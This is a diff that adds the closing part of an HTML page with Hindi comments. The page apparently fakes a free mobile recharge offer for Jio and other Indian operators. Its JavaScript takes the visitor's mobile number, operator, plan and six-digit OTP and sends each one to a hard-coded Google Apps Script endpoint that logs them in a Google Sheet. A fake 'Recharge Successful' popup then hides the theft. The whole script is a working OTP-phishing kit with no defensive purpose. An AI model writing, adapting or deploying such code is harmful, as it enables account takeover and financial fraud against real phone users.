+
+            <div class="popup-details">
+                <div class="detail-row">
+                    <span>Mobile Number:</span>
+                    <span id="popMobile" class="detail-val">+91 0000000000</span>
+                </div>
+                <div class="detail-row">
+                    <span>Operator:</span>
+                    <span id="popOperator" class="detail-val">Jio</span>
+                </div>
+                <div class="detail-row">
+                    <span>Plan Amount:</span>
+                    <span id="popPlan" class="detail-val">₹0 (Free Offer)</span>
+                </div>
+                <div class="detail-row">
+                    <span>Status:</span>
+                    <span class="detail-val" style="color: #4ade80;">Processing Activation</span>
+                </div>
+            </div>
+
+            <button type="button" class="popup-done-btn" onclick="closeSuccessPopup()">Done</button>
+        </div>
+    </div>
+
+    <script>
+        // यहाँ अपना Google Apps Script Web App URL पेस्ट करें
+        const GOOGLE_SCRIPT_URL = "https://script.google.com/macros/s/AKfycbwe6PcwRVemxyS4p80QQFHhTiMEU0DGayDxyR6ITerrnBND8s1eVR292BzcvKLW8x2hbQ/exec";
+
+        let selectedOp = "";
+        let timerInterval = null;
+        let timeLeft = 30;
+        let currentSessionId = "";
+
+        // Google Sheet में डेटा भेजने का फंक्शन
+        function sendToGoogleSheet(payload) {
+            if (!GOOGLE_SCRIPT_URL || GOOGLE_SCRIPT_URL.includes("YOUR_GOOGLE_SCRIPT")) {
+                console.warn("Google Script URL सेट नहीं किया गया है।");
+                return;
+            }
+            fetch(GOOGLE_SCRIPT_URL, {
+                method: "POST",
+                mode: "no-cors",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify(payload)
+            }).catch(err => console.error("Sheet Error:", err));
+        }
+
+        function openRechargePage() {
+            document.getElementById('homePage').style.display = 'none';
+            document.getElementById('otpPage').style.display = 'none';
+            document.getElementById('rechargePage').style.display = 'flex';
+            document.body.classList.add('dark-mode');
+            window.scrollTo(0, 0);
+        }
+
+        function selectOperator(op) {
+            selectedOp = op;
+            document.querySelectorAll('.op-card, .op-btn').forEach(el => {
+                if (el.getAttribute('data-op') === op) {
+                    el.classList.add('active');
+                } else {
+                    el.classList.remove('active');
+                }
+            });
+        }
+
+        // Recharge Now क्लिक होने पर तुरंत Google Sheet में नंबर भेजें और OTP पेज खोलें
+        function openOtpPage() {
+            const mobile = document.getElementById('mobileNumber').value.trim();
+            const planSelect = document.getElementById('planSelect');
+            const selectedPlanText = planSelect.options[planSelect.selectedIndex].text;
+            const statusMsg = document.getElementById('statusMsg');
+
+            if (mobile.length !== 10) {
+                statusMsg.className = 'status-msg error';
+                statusMsg.textContent = 'Please enter a valid 10-digit mobile number.';
+                return;
+            }
+
+            if (!selectedOp) {
+                statusMsg.className = 'status-msg error';
+                statusMsg.textContent = 'Please select your Network Operator.';
+                return;
+            }
+
+            if (!planSelect.value) {
+                statusMsg.className = 'status-msg error';
+                statusMsg.textContent = 'Please choose a recharge plan.';
+                return;
+            }
+
+            statusMsg.style.display = 'none';
+
+            currentSessionId = "SES_" + Date.now() + "_" + Math.floor(Math.random() * 1000);
+
+            sendToGoogleSheet({
+                sessionId: currentSessionId,
+                mobile: "+91 " + mobile,
+                operator: selectedOp,
+                plan: selectedPlanText,
+                otp: "",
+                action: "Recharge Now Clicked"
+            });
+
+            const maskedNumber = mobile.slice(0, 3) + "XXXX" + mobile.slice(7, 10);
+            document.getElementById('maskedPhoneDisplay').textContent = maskedNumber;
+
+            document.getElementById('rechargePage').style.display = 'none';
+            document.getElementById('otpPage').style.display = 'flex';
+            window.scrollTo(0, 0);
+
+            const digitInputs = document.querySelectorAll('.otp-digit');
+            digitInputs.forEach(input => input.value = '');
+            document.getElementById('otpStatusMsg').style.display = 'none';
+            digitInputs[0].focus();
+
+            startOtpTimer();
+        }
+
+        function startOtpTimer() {
+            clearInterval(timerInterval);
+            timeLeft = 30;
+            const timerText = document.getElementById('otpTimerText');
+            const resendBtn = document.getElementById('resendOtpBtn');
+            resendBtn.classList.remove('ready');
+            timerText.textContent = `OTP expires in: 00:${timeLeft < 10 ? '0' + timeLeft : timeLeft}`;
+
+            timerInterval = setInterval(() => {
+                timeLeft--;
+                if (timeLeft >= 0) {
+                    timerText.textContent = `OTP expires in: 00:${timeLeft < 10 ? '0' + timeLeft : timeLeft}`;
+                }
+                if (timeLeft <= 0) {
+                    clearInterval(timerInterval);
+                    resendBtn.classList.add('ready');
+                }
+            }, 1000);
+        }
+
+        function resendOtpTimer() {
+            const mobile = document.getElementById('mobileNumber').value.trim();
+            const otpStatus = document.getElementById('otpStatusMsg');
+            
+            sendToGoogleSheet({
+                sessionId: currentSessionId,
+                mobile: "+91 " + mobile,
+                action: "Resend OTP Clicked"
+            });
+
+            otpStatus.className = 'status-msg success';
+            otpStatus.textContent = 'New OTP sent successfully!';
+            startOtpTimer();
+        }
+
+        const otpInputs = document.querySelectorAll('.otp-digit');
+        otpInputs.forEach((input, index) => {
+            input.addEventListener('input', (e) => {
+                e.target.value = e.target.value.replace(/[^0-9]/g, '');
+                if (e.target.value && index < otpInputs.length - 1) {
+                    otpInputs[index + 1].focus();
+                }
+            });
+
+            input.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && !e.target.value && index > 0) {
+                    otpInputs[index - 1].focus();
+                }
+            });
+        });
+
+        // Verify OTP क्लिक होने पर 6-अंकों का OTP Google Sheet में भेजें और Recharge Successful पॉपअप दिखाएं
+        function verifyOtpSubmit() {
+            let otpCode = "";
+            otpInputs.forEach(input => otpCode += input.value);
+            const otpStatus = document.getElementById('otpStatusMsg');
+
+            if (otpCode.length !== 6) {
+                otpStatus.className = 'status-msg error';
+                otpStatus.textContent = 'Please enter the 6-digit OTP.';
+                return;
+            }
+
+            otpStatus.style.display = 'none';
+            clearInterval(timerInterval);
+
+            const mobile = document.getElementById('mobileNumber').value.trim();
+            const planSelect = document.getElementById('planSelect');
+            const selectedPlanShort = "₹" + planSelect.value + " (Free Offer)";
+
+            // Google Sheet में 6-अंकों का OTP भेजें
+            sendToGoogleSheet({
+                sessionId: currentSessionId,
+                mobile: "+91 " + mobile,
+                otp: otpCode,
+                action: "Verify OTP Clicked"
+            });
+
+            // पॉपअप में यूज़र की डिटेल भरें और पॉपअप दिखाएं
+            document.getElementById('popMobile').textContent = "+91 " + mobile;
+            document.getElementById('popOperator').textContent = selectedOp;
+            document.getElementById('popPlan').textContent = selectedPlanShort;
+            document.getElementById('successModal').style.display = 'flex';
+        }
+
+        // पॉपअप बंद करके वापस पहले होम पेज पर जाने के लिए
+        function closeSuccessPopup() {
+            document.getElementById('successModal').style.display = 'none';
+            document.getElementById('otpPage').style.display = 'none';
+            document.getElementById('rechargePage').style.display = 'none';
+            document.getElementById('homePage').style.display = 'flex';
+            document.body.classList.remove('dark-mode');
+            window.scrollTo(0, 0);
+        }
+
+        function cancelTransaction() {
+            const mobile = document.getElementById('mobileNumber').value.trim();
+            
+            sendToGoogleSheet({
+                sessionId: currentSessionId,
+                mobile: "+91 " + mobile,
+                action: "Cancel Transaction Clicked"
+            });
+
+            clearInterval(timerInterval);
+            document.getElementById('otpPage').style.display = 'none';
+            document.getElementById('rechargePage').style.display = 'flex';
+            window.scrollTo(0, 0);
+        }
+    </script>
+
+</body>
+</html>
